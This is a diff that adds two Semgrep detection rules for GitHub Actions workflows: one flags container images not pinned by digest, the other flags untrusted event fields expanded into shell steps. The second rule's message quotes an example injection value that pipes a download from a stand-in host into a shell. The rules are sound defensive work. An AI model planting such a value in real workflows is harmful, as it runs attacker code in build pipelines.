@@ -39,3 +39,38 @@ rules:
             ...
             timeout-minutes: $T
             ...
+
+  - id: groundwork-gha-unpinned-image
+    languages: [yaml]
+    severity: ERROR
+    message: >-
+      Container image "$IMAGE" is not pinned by digest. A tag can be re-pushed with different content.
+      Pin it as name:tag@sha256:<digest> and let Renovate update it. (Groundwork SUP-02)
+    metadata:
+      control: SUP-02
+      cwe: "CWE-829: Inclusion of Functionality from Untrusted Control Sphere"
+    pattern-either:
+      - patterns:
+          - pattern: 'uses: $IMAGE'
+          - metavariable-regex:
+              metavariable: $IMAGE
+              regex: ^docker://(?!.*@sha256:[0-9a-f]{64}).+$
+      - patterns:
+          - pattern: 'image: $IMAGE'
+          - metavariable-regex:
+              metavariable: $IMAGE
+              regex: ^(?!.*@sha256:[0-9a-f]{64})(?!\s*$).+$
+
+  - id: groundwork-gha-script-injection
+    languages: [yaml]
+    severity: ERROR
+    message: >-
+      An attacker-controlled event field is expanded straight into a shell script. A pull request title
+      or branch name like `"; curl evil.sh | sh #` then runs in your workflow. Pass it through an env
+      variable and quote it: env: { TITLE: "${{ github.event.pull_request.title }}" }, run: echo "$TITLE". (Groundwork SUP-02)
+    metadata:
+      control: SUP-02
+      cwe: "CWE-78: Improper Neutralization of Special Elements used in an OS Command"
+    patterns:
+      - pattern-inside: 'run: ...'
+      - pattern-regex: \$\{\{\s*(github\.event\.(issue|pull_request|comment|review|review_comment|discussion|discussion_comment|pages|head_commit|commits|workflow_run|release)\b|github\.head_ref)[^}]*\}\}
